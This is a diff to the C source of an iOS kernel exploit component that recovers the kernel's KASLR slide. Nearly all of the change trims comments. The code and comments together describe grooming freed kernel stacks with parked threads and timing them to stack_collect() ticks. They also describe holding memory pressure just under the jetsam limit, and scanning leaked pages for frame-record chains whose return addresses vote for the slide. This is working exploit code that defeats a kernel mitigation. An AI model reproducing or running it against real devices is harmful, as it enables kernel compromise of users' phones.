@@ -1,20 +1,6 @@
-/* Freed-page KASLR resolver by @ecc521 (https://x.com/ecc521).
- *
- * kaslr_slide: recover the kernel's KASLR slide from the pages the trigger
- * in leak.c returns, as the user running it. iOS only.
- *
- * Every address that follows a call instruction in __TEXT_EXEC of the
- * exact kernelcache supplied by the app is a static candidate return
- * address. Kernel stacks are the only kernel memory that reaches the free page
- * list unzeroed with return addresses in it (zone elements are zeroed on
- * free): threads park in a pipe read so each holds its stack, are released
- * together, and stack_collect() hands the freed stacks to the free page list
- * at its next 5 s tick, while memory is held so the pageout scan that runs it
- * keeps running. Each leaked 16 KiB page is searched for an AArch64
- * frame-record chain, and each saved return address in one votes for
- * (address - candidate). The slide they agree on is the answer.
- *
- */
+/* Freed-page KASLR resolver by @ecc521. Parked threads release 16 KiB kernel
+ * stacks into the free list. Frame-record return addresses from leaked pages
+ * vote against post-call addresses in the exact kernelcache. */
 #define _DARWIN_C_SOURCE
 #include "kaslr_slide.h"
 
@@ -252,16 +238,8 @@ static int ra_build(void) {
 
 /* --------------------------------------------------------------- groom */
 
-/* Threads asleep in a pipe read hold their kernel stacks (msleep keeps the
- * stack). Closing the write end wakes them all, so PARK stacks go back to the
- * stack free list at once, and stack_collect() hands what exceeds its target
- * to the VM free page list at the next 5 s stack tick.
- *
- * The pool waits on a Mach semaphore between parks, which blocks with a
- * continuation and holds no stack. A park therefore holds PARK stacks only
- * from the first semaphore_signal() to the close, ~13 ms for PARK on 4 cores.
- * A tick inside that window adds PARK to the collection target, which then
- * takes ~20 s to decay, so the window is kept as short as it can be. */
+/* Pipe reads hold kernel stacks. Closing the writer releases them together;
+ * stack_collect() moves excess stacks to the VM free list on its 5 s tick. */
 #define PARK 800
 #define PARK_POOL 1900 /* kern.num_taskthreads is 2048 */
 static semaphore_t park_gate;
@@ -281,9 +259,7 @@ static void* park_thread(void* v) {
     }
 }
 
-/* Grow the pool to n threads. It starts at PARK and grows only when a park
- * is not enough, because at exit every pool thread needs a stack again to
- * terminate, and that is a window like a park's. */
+/* Grow only when one park does not produce stacks. */
 static int park_grow(int n) {
     pthread_attr_t attr;
     if (!park_gate && semaphore_create(mach_task_self(), &park_gate, SYNC_POLICY_FIFO, 0)) return -1;
@@ -329,13 +305,8 @@ static double kstack_park(int n) {
     return held;
 }
 
-/* stack_collect() runs from the pageout garbage collector, which runs only
- * while the pageout scan is active, which is only while free pages are under
- * vm.vm_page_free_target. Incompressible anonymous memory is held to keep them
- * there. An app cannot read the free count, but it can read its own headroom
- * before jetsam; filling to just under that limit is what pushes the device
- * into the pageout scan, since iOS already keeps little memory free.
- * squeeze_hold() runs every groom tick and keeps the hold at that edge. */
+/* Anonymous memory pressure keeps the pageout scan and stack collector active.
+ * The app's remaining allocation headroom bounds the hold below jetsam. */
 #define SQ_CHUNK (16u << 20)
 #define SQ_APP_MARGIN_MIN (384ull << 20)
 #define SQ_HOLD_MAX (5ull << 30)
@@ -378,13 +349,7 @@ static void sq_fill(uint64_t* p, uint64_t x) {
     for (size_t o = seed; o < SQ_CHUNK / 8; o += seed) memcpy(p + o, p, 1u << 20);
 }
 
-/* The process-specific value is the number of bytes this app can allocate
- * before iOS can terminate it for memory pressure. Devices that report at
- * most 5 GiB keep the original 384 MiB reserve. A larger allowance increases
- * only the reserve, so this app never plans to hold more than 5 GiB. This
- * preserves the pressure needed by lower-memory devices and leaves tested
- * 8 GiB devices about 1.5 GiB of headroom instead of filling their complete
- * 6.5 GiB process allowance. */
+/* Keep at least 384 MiB free and never plan to hold more than 5 GiB. */
 static size_t squeeze_margin(size_t available) {
     size_t cap_margin = available > SQ_HOLD_MAX ? available - SQ_HOLD_MAX : 0;
     return cap_margin > SQ_APP_MARGIN_MIN ? cap_margin : SQ_APP_MARGIN_MIN;
@@ -413,20 +378,12 @@ static size_t squeeze(void) {
     return (size_t)sq_n * (SQ_CHUNK >> 20);
 }
 
-/* The controller: called every groom tick. Too little pressure and the pageout
- * scan stops, and with it the collection at the next tick; too much and jetsam
- * takes the app. */
+/* Adjust the hold each groom tick to keep pageout active without jetsam. */
 static void squeeze_hold(void) {
     if (!sq) return;
     size_t avail = os_proc_available_memory();
     if (avail < sq_app_margin / 2 && sq_n > 0) {
-        /* os_proc_available_memory() reports bytes left before iOS can
-         * terminate this app for memory pressure. The controller normally
-         * keeps the target headroom selected above. If another process cuts
-         * that below half, releasing only one 16 MiB chunk per 50 ms pass can
-         * be too slow. Release at most 16 chunks, or 256 MiB, in this pass
-         * and recheck after each chunk. The bound keeps a delayed accounting
-         * update from discarding the complete KASLR pressure hold at once. */
+        /* Release at most 256 MiB when another process halves our headroom. */
         int released = 0;
         do {
             pthread_mutex_lock(&sq_lock);
@@ -508,10 +465,8 @@ static void vote_top(uint32_t* best, uint32_t* v1, uint32_t* v2) {
     *v2 = c;
 }
 
-/* Find the longest frame-record chain in one kernel page and vote with each
- * saved return address on it. Saved x29 is not signed, which makes the chain
- * findable; the saved x30 beside it usually is, which is why the vote uses
- * the low 32 bits. Three links minimum. */
+/* Find the longest frame chain. Unsigned x29 links locate signed x30 returns;
+ * voting uses their low 32 bits and requires at least three links. */
 static void scan_page(const unsigned char* pg) {
     const uint64_t* w = (const uint64_t*)(const void*)pg;
     int best_len = 0, best_off = -1;
@@ -644,9 +599,7 @@ static int kslide_run(const char* kernelcachePath, const char* writableDirectory
         leak_teardown();
         return 2;
     }
-    /* Park before the squeeze: if nothing has run stack_collect() since the
-     * last 5 s stack tick, the pressure the squeeze creates runs it at once.
-     * Otherwise it runs at the next tick. */
+    /* Park before pressure so the current or next stack tick can collect it. */
     double lavg[3] = {0}, plavg[3] = {0}, repulse = 0, last_tick = now();
     uint64_t chains_at_tick = 0;
     int have_lavg = getloadavg(plavg, 3) == 3;
@@ -659,9 +612,7 @@ static int kslide_run(const char* kernelcachePath, const char* writableDirectory
     uint32_t best = 0, v1 = 0, v2 = 0;
     int fired = 0;
     while (!fired && g_stop != 2 && elapsed < budget) {
-        /* The load average and the stack tick are recomputed together
-         * every 5 s, so a change in it marks a tick. With no load
-         * average, assume a tick every 5 s after the last one. */
+        /* A load-average change marks the shared 5 s stack tick. */
         int tick;
         if (have_lavg) {
             getloadavg(lavg, 3);
@@ -675,13 +626,10 @@ static int kslide_run(const char* kernelcachePath, const char* writableDirectory
             repulse = now() + 1.5;
             chains_at_tick = g_chainpages;
         }
-        /* Re-park only when a tick came and went without stacks, and 1.5 s
-         * after it: then the collection has run, and the park's
-         * allocations and frees land well inside one period. */
+        /* Re-park 1.5 s after a tick that produced no stacks. */
         if (repulse && now() >= repulse) {
             repulse = 0;
-            /* Someone else's churn can hold the collection target above
-             * one park; a bigger park still clears it. */
+            /* Double the park when other churn holds the collection target high. */
             if (g_chainpages == chains_at_tick) {
                 park_n = park_n * 2 > PARK_POOL ? PARK_POOL : park_n * 2;
                 park_grow(park_n);
